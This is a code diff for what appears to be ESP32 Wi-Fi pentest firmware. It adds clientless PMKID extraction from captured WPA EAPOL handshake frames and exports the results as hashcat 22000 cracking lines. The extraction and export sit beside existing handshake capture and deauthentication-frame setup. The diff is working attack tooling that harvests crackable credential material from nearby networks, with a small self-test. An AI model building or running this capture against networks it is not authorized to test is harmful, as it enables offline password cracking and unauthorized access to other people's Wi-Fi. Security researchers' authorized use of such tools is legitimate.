@@ -70,6 +70,7 @@ bool littleFsWasFull = false; // true when we exit because LittleFS ran out
 volatile bool littleFsSpaceAvailable = true;
 int num_EAPOL = 0;
 int num_HS = 0;
+int num_PMKID = 0;
 uint32_t packet_counter = 0;
 uint32_t deauth_counter = 0;
 uint32_t beacon_frames = 0;
@@ -105,6 +106,7 @@ const size_t MAX_CAPTURE_SSID_LEN = 32;
 const size_t SNIFFER_QUEUE_DEPTH = 48;
 std::set<uint64_t> handshakeReadyBssids;
 portMUX_TYPE handshakeReadyMux = portMUX_INITIALIZER_UNLOCKED;
+std::set<uint64_t> pmkidSavedBssids; // APs whose PMKID was already written this session
 std::set<uint64_t> handshakeBeaconLogged;
 
 // --- New globals for beacon last-seen tracking & cleanup ---
@@ -174,6 +176,17 @@ static FrameInfo analyzeFrame(wifi_promiscuous_pkt_t *pkt);
 static String resolveSsidForFrame(FrameInfo &info,
                                   const wifi_promiscuous_pkt_t *packet);
 static void registerBeacon(const uint8_t *apAddr);
+
+// --- PMKID / hashcat 22000 export ---
+// Extracts the RSN PMKID KDE (OUI 00-0F-AC, type 04) from a captured EAPOL-Key
+// M1 frame. Returns true and fills pmkid/ap/sta when a non-zero PMKID is found.
+static bool extractPmkidFromEapol(const uint8_t *payload, int len,
+                                  uint8_t pmkid_out[16], uint8_t ap_out[6],
+                                  uint8_t sta_out[6]);
+// Writes one hashcat 22000 line (WPA*01*...) for a captured PMKID, de-duped per
+// AP for the session. Runs only in the writer task (safe for SD I/O).
+static void savePmkidHc22000(const wifi_promiscuous_pkt_t *packet,
+                             const char *ssidLabel);
 
 // --- New helper prototypes ---
 static void cleanupStaleBeacons();
@@ -359,6 +372,148 @@ void saveHandshake(const wifi_promiscuous_pkt_t *packet, bool beacon, FS &Fs,
   fichierPcap.write(packet->payload, packet->rx_ctrl.sig_len);
   fichierPcap.close();
 }
+
+//===== PMKID extraction + hashcat 22000 export =====//
+
+// Offsets inside the EAPOL-Key body (from the descriptor type byte) up to the
+// start of the Key Data Length field. WPA2 key MIC is 16 bytes.
+// desc(1)+keyinfo(2)+keylen(2)+replay(8)+nonce(32)+iv(16)+rsc(8)+id(8)+mic(16)
+static const int EAPOL_KEY_DATA_LEN_OFFSET = 93;
+
+static bool extractPmkidFromEapol(const uint8_t *payload, int len,
+                                  uint8_t pmkid_out[16], uint8_t ap_out[6],
+                                  uint8_t sta_out[6]) {
+  if (!payload || len < 36)
+    return false;
+
+  // QoS data frames push the LLC/SNAP header forward by 2 bytes.
+  const int macHdr = ((payload[0] & 0x0F) == 0x08) ? 26 : 24;
+
+  // Confirm LLC/SNAP + EAPOL ethertype (0x888E) right after the MAC header.
+  if (len < macHdr + 8)
+    return false;
+  const uint8_t *snap = payload + macHdr;
+  if (!(snap[0] == 0xAA && snap[1] == 0xAA && snap[2] == 0x03 &&
+        snap[6] == 0x88 && snap[7] == 0x8E))
+    return false;
+
+  // EAPOL header (4) then EAPOL-Key body.
+  const int eapolBody = macHdr + 8 + 4;
+  const int keyDataLenOff = eapolBody + EAPOL_KEY_DATA_LEN_OFFSET;
+  if (len < keyDataLenOff + 2)
+    return false;
+
+  // Only M1 (AP->STA) carries the PMKID: Key Info has ACK set, MIC clear.
+  const uint16_t keyInfo = (payload[eapolBody + 1] << 8) | payload[eapolBody + 2];
+  const bool ack = keyInfo & (1 << 7);
+  const bool mic = keyInfo & (1 << 8);
+  if (!ack || mic)
+    return false;
+
+  const int keyDataLen = (payload[keyDataLenOff] << 8) | payload[keyDataLenOff + 1];
+  const int keyDataOff = keyDataLenOff + 2;
+  if (keyDataLen < 20 || len < keyDataOff + keyDataLen)
+    return false;
+
+  // Scan the Key Data for the RSN PMKID KDE: ... 00 0F AC 04 <16 PMKID>.
+  for (int i = keyDataOff; i + 4 + 16 <= keyDataOff + keyDataLen; i++) {
+    if (payload[i] == 0x00 && payload[i + 1] == 0x0F && payload[i + 2] == 0xAC &&
+        payload[i + 3] == 0x04) {
+      const uint8_t *pmkid = payload + i + 4;
+      bool allZero = true;
+      for (int b = 0; b < 16; b++)
+        if (pmkid[b] != 0) {
+          allZero = false;
+          break;
+        }
+      if (allZero)
+        return false; // zero PMKID is not usable
+      memcpy(pmkid_out, pmkid, 16);
+      memcpy(sta_out, payload + 4, 6);  // addr1 = destination = STA
+      memcpy(ap_out, payload + 10, 6);  // addr2 = source = AP (BSSID)
+      return true;
+    }
+  }
+  return false;
+}
+
+static void appendHex(String &dst, const uint8_t *data, size_t n) {
+  static const char hx[] = "0123456789abcdef";
+  for (size_t i = 0; i < n; i++) {
+    dst += hx[data[i] >> 4];
+    dst += hx[data[i] & 0x0F];
+  }
+}
+
+static void savePmkidHc22000(const wifi_promiscuous_pkt_t *packet,
+                             const char *ssidLabel) {
+  uint8_t pmkid[16], ap[6], sta[6];
+  if (!extractPmkidFromEapol(packet->payload, packet->rx_ctrl.sig_len, pmkid, ap,
+                             sta))
+    return;
+
+  uint64_t apKey = macToKey(ap);
+  if (pmkidSavedBssids.find(apKey) != pmkidSavedBssids.end())
+    return; // already have this AP's PMKID this session
+
+  // hashcat 22000 PMKID line: WPA*01*<pmkid>*<ap>*<sta>*<essid_hex>***
+  String line = "WPA*01*";
+  appendHex(line, pmkid, 16);
+  line += "*";
+  appendHex(line, ap, 6);
+  line += "*";
+  appendHex(line, sta, 6);
+  line += "*";
+  if (ssidLabel && ssidLabel[0] && strcmp(ssidLabel, "UNKNOWN") != 0)
+    appendHex(line, (const uint8_t *)ssidLabel, strlen(ssidLabel));
+  line += "***\n";
+
+  if (lockFileMutex(pdMS_TO_TICKS(200))) {
+    File f = activeFs->open("/WillyPCAP/pmkid/pmkid.hc22000", FILE_APPEND);
+    if (f) {
+      f.print(line);
+      f.close();
+      pmkidSavedBssids.insert(apKey);
+      num_PMKID++;
+    }
+    unlockFileMutex();
+  }
+}
+
+#ifdef WILLY_PMKID_SELFTEST
+// Minimal self-check: a synthetic non-QoS EAPOL M1 with a PMKID KDE must parse.
+static void pmkidSelfTest() {
+  uint8_t f[200];
+  memset(f, 0, sizeof(f));
+  f[0] = 0x88; // keep non-QoS path: (f[0] & 0x0F)=0x08 would be QoS -> use 0x08? no
+  f[0] = 0x08; // data frame, non-QoS subtype -> macHdr 24
+  for (int i = 0; i < 6; i++) {
+    f[4 + i] = 0xAA;  // STA
+    f[10 + i] = 0xBB; // AP
+  }
+  uint8_t snap[8] = {0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8E};
+  memcpy(f + 24, snap, 8);
+  const int body = 24 + 8 + 4;
+  f[body + 1] = 0x00;
+  f[body + 2] = 0x80; // key info: ACK set (bit7), MIC clear
+  const int kdl = body + EAPOL_KEY_DATA_LEN_OFFSET;
+  f[kdl] = 0x00;
+  f[kdl + 1] = 0x16; // key data len = 22 (DD 14 00 0F AC 04 + 16)
+  int kd = kdl + 2;
+  f[kd] = 0xDD;
+  f[kd + 1] = 0x14;
+  f[kd + 2] = 0x00;
+  f[kd + 3] = 0x0F;
+  f[kd + 4] = 0xAC;
+  f[kd + 5] = 0x04;
+  for (int i = 0; i < 16; i++)
+    f[kd + 6 + i] = 0x10 + i;
+  uint8_t pm[16], ap[6], sta[6];
+  bool ok = extractPmkidFromEapol(f, kd + 6 + 16, pm, ap, sta);
+  Serial.printf("[PMKID selftest] parse=%d ap0=%02X sta0=%02X pm0=%02X\n", ok,
+                ap[0], sta[0], pm[0]);
+}
+#endif
 
 static String sanitizeSsid(const char *ssid) {
   if (!ssid || ssid[0] == '\0') {
@@ -676,6 +831,9 @@ static void ensureDirectories(FS &Fs) {
   if (!Fs.exists("/WillyPCAP/handshakes")) {
     Fs.mkdir("/WillyPCAP/handshakes");
   }
+  if (!Fs.exists("/WillyPCAP/pmkid")) {
+    Fs.mkdir("/WillyPCAP/pmkid");
+  }
 }
 
 static void openDeauthFile(FS &Fs) {
@@ -785,6 +943,10 @@ static void handleHandshakeWrite(const SnifferQueueItem &item) {
     return;
   }
   saveHandshake(item.packet, item.isBeacon, *activeFs, item.ssid);
+  // EAPOL M1 frames may carry an RSN PMKID: export it clientless to hashcat
+  // 22000 alongside the pcap. No-op for beacons and non-M1 frames.
+  if (!item.isBeacon && item.isHandshakeFrame)
+    savePmkidHc22000(item.packet, item.ssid);
 }
 
 static void handleDeauthWrite(const SnifferQueueItem &item) {
@@ -1220,6 +1382,8 @@ void sniffer_setup() {
   lastLittleFsCheck = millis();
   num_EAPOL = 0;
   num_HS = 0;
+  num_PMKID = 0;
+  pmkidSavedBssids.clear();
   packet_counter = 0;
   deauth_tmp = millis();
   // Prepare deauth frame for each AP record
@@ -1439,7 +1603,7 @@ void sniffer_setup() {
                               String(all_wifi_channels[ch]) + " (Next)",
                           tftWidth - 10, tftHeight - 18, 1);
       tft.drawString(" EAPOL: " + String(num_EAPOL) + " HS: " + String(num_HS) +
-                         " ",
+                         " PMKID: " + String(num_PMKID) + " ",
                      10, tftHeight - 18);
       tft.drawCentreString("Packets " + String(packet_counter), tftWidth / 2,
                            tftHeight - 26, 1);
